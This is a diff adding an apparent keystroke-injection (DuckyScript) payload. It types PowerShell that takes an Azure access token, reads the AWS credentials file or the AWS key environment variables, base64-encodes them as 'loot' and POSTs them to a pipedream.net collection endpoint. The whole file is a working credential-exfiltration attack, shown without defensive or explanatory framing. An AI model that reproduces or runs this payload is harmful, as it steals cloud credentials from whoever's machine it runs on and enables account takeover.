@@ -1,0 +1,13 @@
+DEFINE #ENDPOINT https://xxxxxxxxxxxxxxxx.m.pipedream.net
+STRING $userProfile = [System.Environment]::GetFolderPath([System.Environment+SpecialFolder]::UserProfile)
+STRING $token = az account get-access-token
+STRING ($az_encoded = [Convert]::ToBase64String([System.Text.Encoding]::UTF8.GetBytes($token)))
+STRING $creds = $userProfile + "\.aws\credentials"
+STRING echo $creds
+STRING $keys = if (Test-Path -Path $creds -PathType Leaf) {Get-Content -Path $creds} else
+STRING {echo "AWS_ACCESS_KEY_ID = ${env:AWS_ACCESS_KEY_ID} AWS_SECRET_ACCESS_KEY = ${env:AWS_SECRET_ACCESS_KEY}"}
+STRING $aws_encoded = [Convert]::ToBase64String([System.Text.Encoding]::UTF8.GetBytes($keys))
+STRING $endpoint = ''
+STRING $loot = '{""az"":""' + $az_encoded + '"",""aws"":""' + $aws_encoded + '""}'
+STRING $response = Invoke-RestMethod -Uri #ENDPOINT -Method Post -ContentType 'application/json' -Body $loot
+STRING $response
